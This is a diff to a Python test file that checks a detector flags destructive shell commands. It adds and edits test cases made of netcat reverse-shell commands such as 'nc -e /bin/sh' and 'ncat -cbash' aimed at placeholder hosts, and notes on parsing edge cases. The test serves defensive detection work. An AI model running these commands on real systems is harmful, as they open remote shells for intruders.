@@ -534,13 +534,16 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         "nc -ebash 10.0.0.1 4444",
         "nc 10.0.0.1 4444 -ebash",
         "ncat -cbash 10.0.0.1 4444",
+        "nc -eksh 10.0.0.1 4444",
         "nc.exe -ecmd.exe 10.0.0.1 4444",
         # A backslash at the end of a line continues the command.
         "nc -lvnp 4444 \\\n  -e /bin/sh",
-        # Dots and words inside an operand, or after the option, do not end the command early.
+        # Operands that contain dots, parentheses or words such as `or` do not end the command early.
         "nc or.example.com 4444 -e /bin/sh",
         "nc $(cat ip) 4444 -e /bin/sh",
-        "nc -e /bin/sh 10.0.0.1 4444 # or use bash",
+        "nc <IP or hostname> <port> -e /bin/bash",
+        "nc (your IP) (port) -e /bin/bash",
+        "nc ... -e /bin/sh",
         # Redirections belong to the netcat command, so options after them still count.
         "nc -v 10.0.0.1 4444 2>/tmp/nc.log -e /bin/sh",
         "nc 10.0.0.1 4444 2>&1 -e /bin/sh",
